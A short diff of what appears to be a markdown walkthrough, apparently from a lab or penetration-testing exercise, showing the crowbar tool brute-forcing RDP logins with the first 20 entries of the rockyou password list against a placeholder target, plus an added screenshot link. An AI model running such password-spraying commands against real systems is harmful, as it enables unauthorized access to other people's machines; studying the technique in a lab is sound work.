@@ -36,9 +36,10 @@ Will use the first 20 passwords
 ```
  head -n 20 rockyou.txt > password 
 
- crowbar -b rdp - u [user]  -C password.txt -s [ip target/32 ]  
+ crowbar -b rdp - u [user]  -C password.txt -s [ip target/32]  -n 1
 
 ```
 
+<img width="917" height="102" alt="image" src="https://github.com/user-attachments/assets/b3596ce2-6d95-4182-a9a1-b025bb6faaff" />
 
 
